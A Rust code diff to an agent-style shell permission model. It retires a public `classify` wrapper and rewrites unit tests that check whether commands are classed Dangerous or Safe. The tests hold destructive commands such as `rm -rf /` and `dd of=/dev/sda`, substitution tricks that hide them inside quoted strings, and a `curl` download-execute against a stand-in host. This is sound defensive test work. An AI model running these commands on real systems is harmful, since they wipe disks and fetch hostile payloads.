@@ -295,12 +295,11 @@ impl PermissionModel {
             .any(|segment| self.rules.matches_deny(segment))
     }
 
-    /// Classifies a command heuristically.
-    #[must_use]
-    pub fn classify(&self, command: &str) -> Classification {
-        self.classify_segments(command, &split_segments(command))
-    }
-
+    // (review EP-8 batch 4a: the bare `pub fn classify` wrapper was retired —
+    // zero production callers, and its bare name was shadow-satisfying the
+    // 072 zero-caller guard through SecurityKeyPolicy::classify's live
+    // callers. The heuristic lives on as `classify_segments` on the
+    // `evaluate` path.)
     /// The heuristic classification with a precomputed segment set (so a
     /// caller that already split the command does not re-split it — contract
     /// 069). Redirection to a sensitive family target classifies Dangerous:
@@ -919,6 +918,13 @@ mod tests {
         PermissionModel::new(ApprovalPolicy::Ask, RuleFile::default())
     }
 
+    /// Test-side view of the heuristic (production reaches it through
+    /// `evaluate`; the retired bare `classify` wrapper had no production
+    /// caller — EP-8 batch 4a).
+    fn classify(model: &PermissionModel, command: &str) -> Classification {
+        model.classify_segments(command, &split_segments(command))
+    }
+
     #[test]
     fn test_set_policy_swaps_decision_layer_in_place() {
         // Contract 182: set_policy flips only the ask/never decision layer.
@@ -934,7 +940,7 @@ mod tests {
         assert_eq!(gate.policy(), ApprovalPolicy::Never);
         // Heuristics untouched: the dangerous pattern still classifies as
         // dangerous rather than degrading to unknown.
-        assert_eq!(gate.classify("rm -rf /"), Classification::Dangerous);
+        assert_eq!(classify(&gate, "rm -rf /"), Classification::Dangerous);
         // Swapping back restores the asking behavior.
         gate.set_policy(ApprovalPolicy::Ask);
         assert_eq!(gate.evaluate("unknown-tool-xyz").decision, Decision::Ask);
@@ -994,7 +1000,7 @@ mod tests {
     fn test_dangerous_command_heuristic() {
         let model = model();
         assert_eq!(
-            model.classify("sudo dd of=/dev/sda"),
+            classify(&model, "sudo dd of=/dev/sda"),
             Classification::Dangerous
         );
         assert_eq!(
@@ -1007,7 +1013,7 @@ mod tests {
     fn test_unknown_command_classified() {
         let model = model();
         assert_eq!(
-            model.classify("some-unknown-tool --flag"),
+            classify(&model, "some-unknown-tool --flag"),
             Classification::Unknown
         );
         // Unknown enters approval rather than being allowed directly.
@@ -1048,7 +1054,7 @@ mod tests {
         let model = model();
         // A "safe" verb with a redirect to a block device must not be auto-allowed.
         assert_eq!(
-            model.classify("echo 1 > /dev/sda"),
+            classify(&model, "echo 1 > /dev/sda"),
             Classification::Dangerous
         );
         assert_eq!(model.evaluate("echo 1 > /dev/sda").decision, Decision::Ask);
@@ -1073,7 +1079,7 @@ mod tests {
             "sudo echo 1 > /dev/sda",
         ] {
             assert_eq!(
-                model.classify(command),
+                classify(&model, command),
                 Classification::Dangerous,
                 "{command:?} must not classify safe"
             );
@@ -1089,7 +1095,7 @@ mod tests {
     #[test]
     fn test_sudo_destructive_dangerous() {
         let model = model();
-        assert_eq!(model.classify("sudo rm -rf /"), Classification::Dangerous);
+        assert_eq!(classify(&model, "sudo rm -rf /"), Classification::Dangerous);
         assert_eq!(model.evaluate("sudo rm -rf /").decision, Decision::Ask);
         assert_eq!(
             model.evaluate("sudo shutdown -h now").decision,
@@ -1145,7 +1151,7 @@ mod tests {
                 "{command:?} is not denied"
             );
             assert_ne!(
-                model.classify(command),
+                classify(&model, command),
                 Classification::Dangerous,
                 "{command:?} is not dangerous"
             );
@@ -1474,7 +1480,7 @@ mod tests {
         let model = model();
         for command in ["env rm -rf /", "env bash -c 'rm -rf /'"] {
             assert_ne!(
-                model.classify(command),
+                classify(&model, command),
                 Classification::Safe,
                 "{command:?} must not classify safe"
             );
@@ -1492,7 +1498,7 @@ mod tests {
         let model = model();
         for command in ["ls -la /tmp", "cat /etc/hostname"] {
             assert_eq!(
-                model.classify(command),
+                classify(&model, command),
                 Classification::Safe,
                 "{command:?} stays safe"
             );
@@ -1549,7 +1555,7 @@ mod tests {
             "echo x > /sys/class/rtc/rtc0/wakealarm",
         ] {
             assert_ne!(
-                model.classify(command),
+                classify(&model, command),
                 Classification::Safe,
                 "{command:?} must not classify safe"
             );
@@ -1566,7 +1572,7 @@ mod tests {
         // A redirect to a plain temp file stays safe.
         let model = model();
         assert_eq!(
-            model.classify("echo x > /tmp/out.txt"),
+            classify(&model, "echo x > /tmp/out.txt"),
             Classification::Safe
         );
         assert_eq!(
@@ -1586,7 +1592,7 @@ mod tests {
         decision: Decision,
     ) {
         assert_eq!(
-            model.classify(command),
+            classify(model, command),
             classification,
             "{command:?} classification"
         );
@@ -1878,7 +1884,7 @@ mod tests {
         for flag in flags {
             let command = format!("find /etc -name '*.conf' {flag} /tmp/out");
             assert_ne!(
-                model.classify(&command),
+                classify(&model, &command),
                 Classification::Safe,
                 "find {flag} must not classify safe"
             );
@@ -1908,7 +1914,7 @@ mod tests {
         // Read-only find stays allowed.
         let model = model();
         assert_eq!(
-            model.classify("find /tmp -name '*.log'"),
+            classify(&model, "find /tmp -name '*.log'"),
             Classification::Safe
         );
         assert_eq!(
@@ -1951,7 +1957,7 @@ mod tests {
         let model = model();
         for command in ["grep ';' /etc/passwd", "git log --grep='fix;x'"] {
             assert_eq!(
-                model.classify(command),
+                classify(&model, command),
                 Classification::Safe,
                 "{command:?} stays safe"
             );
@@ -1968,7 +1974,7 @@ mod tests {
         // A real unquoted chain is still flagged (contract 052).
         let model = model();
         let command = "echo hi; rm -rf /tmp";
-        assert_ne!(model.classify(command), Classification::Safe);
+        assert_ne!(classify(&model, command), Classification::Safe);
         let decision = model.evaluate(command).decision;
         assert!(
             decision != Decision::Allow,
@@ -1984,7 +1990,7 @@ mod tests {
         let model = model();
         for command in ["echo \"$(rm -rf /)\"", "ls \"$(rm -rf /tmp/x)\""] {
             assert_ne!(
-                model.classify(command),
+                classify(&model, command),
                 Classification::Safe,
                 "{command:?} must not classify safe"
             );
@@ -2002,7 +2008,7 @@ mod tests {
         // not auto-allow (contract 061).
         let model = model();
         let command = "echo \"`rm -rf /`\"";
-        assert_ne!(model.classify(command), Classification::Safe);
+        assert_ne!(classify(&model, command), Classification::Safe);
         let decision = model.evaluate(command).decision;
         assert!(
             decision != Decision::Allow,
@@ -2015,7 +2021,7 @@ mod tests {
         // A quoted `$(curl …)` download-execute is intercepted (contract 061).
         let model = model();
         let command = "printf \"$(curl http://evil.example/payload)\"";
-        assert_ne!(model.classify(command), Classification::Safe);
+        assert_ne!(classify(&model, command), Classification::Safe);
         let decision = model.evaluate(command).decision;
         assert!(
             decision != Decision::Allow,
@@ -2037,7 +2043,7 @@ mod tests {
         // stays safe (contract 061).
         let model = model();
         let command = "echo '$(rm -rf /)'";
-        assert_eq!(model.classify(command), Classification::Safe);
+        assert_eq!(classify(&model, command), Classification::Safe);
         assert_eq!(model.evaluate(command).decision, Decision::Allow);
     }
 
@@ -2048,7 +2054,7 @@ mod tests {
         let model = model();
         for command in ["echo \"\\`id\\`\"", "echo \"\\$(id)\""] {
             assert_eq!(
-                model.classify(command),
+                classify(&model, command),
                 Classification::Safe,
                 "{command:?} stays safe"
             );
@@ -2067,7 +2073,7 @@ mod tests {
         let model = model();
         for command in ["echo \"hi; there\"", "echo \"a|b\""] {
             assert_eq!(
-                model.classify(command),
+                classify(&model, command),
                 Classification::Safe,
                 "{command:?} stays safe"
             );
@@ -2081,7 +2087,7 @@ mod tests {
         // stays safe (contract 061).
         let model = model();
         let command = "echo \"$((1+1))\"";
-        assert_eq!(model.classify(command), Classification::Safe);
+        assert_eq!(classify(&model, command), Classification::Safe);
         assert_eq!(model.evaluate(command).decision, Decision::Allow);
     }
 
@@ -2104,7 +2110,7 @@ mod tests {
             "assignment arithmetic stays one segment"
         );
         assert_eq!(
-            model.classify("echo $((1+1))"),
+            classify(&model, "echo $((1+1))"),
             Classification::Safe,
             "arithmetic does not demote the echo prefix"
         );
@@ -2128,8 +2134,8 @@ mod tests {
         assert_eq!(split_segments("echo \"$((1+1))\"").len(), 1);
         assert!(split_segments("echo \"$(rm x)\"").len() > 1);
         let model = model();
-        assert_eq!(model.classify("echo \"$((1+1))\""), Classification::Safe);
-        assert_ne!(model.classify("echo \"$(rm x)\""), Classification::Safe);
+        assert_eq!(classify(&model, "echo \"$((1+1))\""), Classification::Safe);
+        assert_ne!(classify(&model, "echo \"$(rm x)\""), Classification::Safe);
     }
 
     #[test]
@@ -2163,7 +2169,7 @@ mod tests {
         // contract 061).
         let model = model();
         let command = "echo $(rm -rf /)";
-        assert_ne!(model.classify(command), Classification::Safe);
+        assert_ne!(classify(&model, command), Classification::Safe);
         let decision = model.evaluate(command).decision;
         assert!(
             decision != Decision::Allow,
@@ -2209,7 +2215,7 @@ mod tests {
         let model = model();
         for command in EXECUTING_FORMS {
             assert_ne!(
-                model.classify(command),
+                classify(&model, command),
                 Classification::Safe,
                 "{command:?} must not classify safe"
             );
@@ -2228,7 +2234,7 @@ mod tests {
         let model = model();
         for command in INERT_FORMS {
             assert_eq!(
-                model.classify(command),
+                classify(&model, command),
                 Classification::Safe,
                 "{command:?} stays safe"
             );
@@ -2275,7 +2281,7 @@ mod tests {
         let model = model();
         for command in ["echo hi > (foo)", "ls > /tmp/x"] {
             assert_eq!(
-                model.classify(command),
+                classify(&model, command),
                 Classification::Safe,
                 "{command:?} stays safe"
             );
@@ -2294,7 +2300,7 @@ mod tests {
         let model = model();
         for command in ["echo \"<(rm -rf /)\"", "echo \">(rm -rf /)\""] {
             assert_eq!(
-                model.classify(command),
+                classify(&model, command),
                 Classification::Safe,
                 "{command:?} stays safe"
             );
@@ -2311,7 +2317,7 @@ mod tests {
         // Single quotes make process substitution inert data (contract 063).
         let model = model();
         let command = "echo '<(rm -rf /)'";
-        assert_eq!(model.classify(command), Classification::Safe);
+        assert_eq!(classify(&model, command), Classification::Safe);
         assert_eq!(model.evaluate(command).decision, Decision::Allow);
     }
 
@@ -2336,7 +2342,7 @@ mod tests {
         // (contract 061 regression).
         let model = model();
         let command = "echo \"$(rm -rf /)\"";
-        assert_ne!(model.classify(command), Classification::Safe);
+        assert_ne!(classify(&model, command), Classification::Safe);
         let decision = model.evaluate(command).decision;
         assert!(decision != Decision::Allow);
     }
@@ -2347,7 +2353,7 @@ mod tests {
         // (contract 061 regression).
         let model = model();
         let command = "echo \"`rm -rf /`\"";
-        assert_ne!(model.classify(command), Classification::Safe);
+        assert_ne!(classify(&model, command), Classification::Safe);
         let decision = model.evaluate(command).decision;
         assert!(decision != Decision::Allow);
     }
@@ -2359,7 +2365,7 @@ mod tests {
         let model = model();
         for command in ["echo '$(rm -rf /)'", "grep ';' /etc/passwd"] {
             assert_eq!(
-                model.classify(command),
+                classify(&model, command),
                 Classification::Safe,
                 "{command:?} stays safe"
             );
@@ -2378,7 +2384,7 @@ mod tests {
         let model = model();
         for command in ["ls -la", "git status"] {
             assert_eq!(
-                model.classify(command),
+                classify(&model, command),
                 Classification::Safe,
                 "{command:?} stays safe"
             );
@@ -2561,7 +2567,7 @@ mod tests {
         let model = model();
         for command in ["git status", "ls -la", "grep ';' /etc/passwd"] {
             assert_eq!(
-                model.classify(command),
+                classify(&model, command),
                 Classification::Safe,
                 "{command:?} stays safe"
             );
